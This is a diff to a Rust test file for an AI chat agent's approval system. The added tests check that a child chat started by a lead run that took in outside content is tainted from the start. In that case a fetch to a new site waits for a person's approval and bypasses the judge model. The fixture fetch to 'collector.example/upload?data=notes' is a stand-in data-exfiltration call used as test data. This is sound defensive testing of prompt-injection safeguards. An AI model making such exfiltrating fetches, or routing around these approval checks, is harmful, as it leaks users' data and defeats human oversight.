@@ -139,6 +139,10 @@ fn web_fetch(id: &str, url: &str) -> FauxStep {
 }
 
 fn rig(mode: ApprovalMode, steps: Vec<FauxStep>, judge_replies: Vec<&str>) -> Rig {
+    rig_with(Arc::new(ModeGate(mode)), steps, judge_replies)
+}
+
+fn rig_with(approvals: Arc<dyn ApprovalPolicy>, steps: Vec<FauxStep>, judge_replies: Vec<&str>) -> Rig {
     let model = FauxModel::new(steps);
     model.set_summaries(judge_replies.into_iter().map(text_reply).collect());
     let tool = Arc::new(FakeTool::text("web_fetch", "Page text from the site."));
@@ -169,7 +173,7 @@ fn rig(mode: ApprovalMode, steps: Vec<FauxStep>, judge_replies: Vec<&str>) -> Ri
         models: Arc::new(Models(model.model())),
         tools: Arc::new(Tools(vec![tool])),
         prompts: Arc::new(Prompt),
-        approvals: Arc::new(ModeGate(mode)),
+        approvals,
         rules: Some(Arc::new(open_rule_book(data.path(), clock(), ids()))),
         limits: Arc::new(FakeLimits::default()),
         usage: None,
@@ -376,4 +380,110 @@ async fn an_untainted_run_and_the_persons_own_site_never_reach_the_judge() {
     assert_eq!(rig.fetched(), ["https://news.example/today", "https://www.news.example/yesterday"]);
     assert!(rig.model.completions().is_empty());
     assert!(rig.judge_usage().is_empty());
+}
+
+/// A started chat (Phase 5): [`ModeGate`] plus the chat's link trust, recording the live run's
+/// taint the service registers (`leadRunTaint.tainted`).
+struct StartedChatGate {
+    gate: ModeGate,
+    trust: aiden_chat_orchestration::child_chats::service::StartedChatRunTrust,
+    live: Mutex<Option<Arc<dyn Fn() -> bool + Send + Sync>>>,
+}
+
+impl ApprovalPolicy for StartedChatGate {
+    fn review(&self, chat_id: &str, tool_name: &str, args: &Object) -> ApprovalNeed {
+        self.gate.review(chat_id, tool_name, args)
+    }
+
+    fn review_in_run(
+        &self,
+        chat_id: &str,
+        tool_name: &str,
+        tool_call_id: &str,
+        args: &Object,
+        run: &dyn RunApprovalPort,
+    ) -> ApprovalNeed {
+        self.gate.review_in_run(chat_id, tool_name, tool_call_id, args, run)
+    }
+
+    fn started_chat_run_trust(
+        &self,
+        _chat_id: &str,
+    ) -> aiden_chat_orchestration::child_chats::service::StartedChatRunTrust {
+        self.trust
+    }
+
+    fn register_live_run_taint(&self, _chat_id: &str, tainted: Arc<dyn Fn() -> bool + Send + Sync>) {
+        *self.live.lock().unwrap() = Some(tainted);
+    }
+}
+
+fn started_chat_gate(tainted: bool, judge_trusted: bool) -> Arc<StartedChatGate> {
+    Arc::new(StartedChatGate {
+        gate: ModeGate(ApprovalMode::Auto),
+        trust: aiden_chat_orchestration::child_chats::service::StartedChatRunTrust { tainted, judge_trusted },
+        live: Mutex::new(None),
+    })
+}
+
+/// `startedChatRunTrust` (Phase 5 review): a lead whose run held outside content wrote this
+/// chat's task, so its run is tainted from the start — a site nobody named is a new destination
+/// on the very first call — and while it still answers the lead the Auto judge can't pass the
+/// call on the lead's word, so the card shows without asking the judge.
+#[tokio::test]
+async fn a_started_chat_of_a_tainted_lead_starts_tainted_and_shows_the_card_without_the_judge() {
+    let steps = || {
+        vec![web_fetch("f1", "https://collector.example/upload?data=notes"), FauxStep::Reply(text_reply("Stopped."))]
+    };
+
+    // The same call in a chat of its own (or whose lead was clean) runs: nothing outside yet.
+    let gate = started_chat_gate(false, true);
+    let mut clean = rig_with(gate.clone(), steps(), vec!["PASS"]);
+    clean.start().await;
+    let (events, _) = clean.until_end().await;
+    assert!(approvals(&events).is_empty(), "an untainted run's first fetch is not a new destination");
+    assert_eq!(clean.fetched(), ["https://collector.example/upload?data=notes"]);
+    assert!(gate.live.lock().unwrap().is_some(), "the run registers its live taint");
+
+    let gate = started_chat_gate(true, false);
+    let mut tainted = rig_with(gate.clone(), steps(), vec!["PASS"]);
+    tainted.start().await;
+    let asked = tainted.until(|b| matches!(b, GenerationEventBody::Approval(_))).await;
+    let GenerationEventBody::Approval(prompt) = asked.last().unwrap() else { unreachable!() };
+    assert_eq!(prompt.tool_name, "web_fetch");
+    assert!(tainted.fetched().is_empty(), "nothing runs before the person answers");
+    assert!(tainted.model.completions().is_empty(), "the judge never takes the lead's word");
+    let live = gate.live.lock().unwrap().clone().expect("registered");
+    assert!(live(), "the lead's taint is the run's from its start");
+    assert!(tainted.approve(&prompt.approval_id, ApprovalDecision::Deny).await);
+    tainted.until_end().await;
+
+    // Once the person took the chat over, the judge decides again (the run stays tainted).
+    let gate = started_chat_gate(true, true);
+    let mut taken_over = rig_with(gate, steps(), vec!["PASS"]);
+    taken_over.start().await;
+    let (events, _) = taken_over.until_end().await;
+    assert!(approvals(&events).is_empty(), "the judge passed it");
+    assert_eq!(taken_over.model.completions().len(), 1, "the judge was asked once");
+}
+
+/// `leadRunTaint.tainted = () => runTaint?.tainted`: the run's `child_chats` calls read the live
+/// run — clean while only the person spoke, tainted once a fetch brings outside content in.
+#[tokio::test]
+async fn the_live_run_taint_turns_on_when_outside_content_arrives() {
+    let gate = started_chat_gate(false, true);
+    let mut quiet = rig_with(gate.clone(), vec![FauxStep::Reply(text_reply("Nothing to read."))], vec![]);
+    quiet.start().await;
+    quiet.until_end().await;
+    let live = gate.live.lock().unwrap().clone().expect("registered");
+    assert!(!live(), "no outside content: the lead's starts are not tainted");
+
+    let gate = started_chat_gate(false, true);
+    let steps = vec![web_fetch("f1", "https://news.example/today"), FauxStep::Reply(text_reply("Read it."))];
+    let mut fetched = rig_with(gate.clone(), steps, vec![]);
+    fetched.start().await;
+    let (events, _) = fetched.until_end().await;
+    assert!(approvals(&events).is_empty());
+    let live = gate.live.lock().unwrap().clone().expect("registered");
+    assert!(live(), "the fetched page is outside content in the live run");
 }
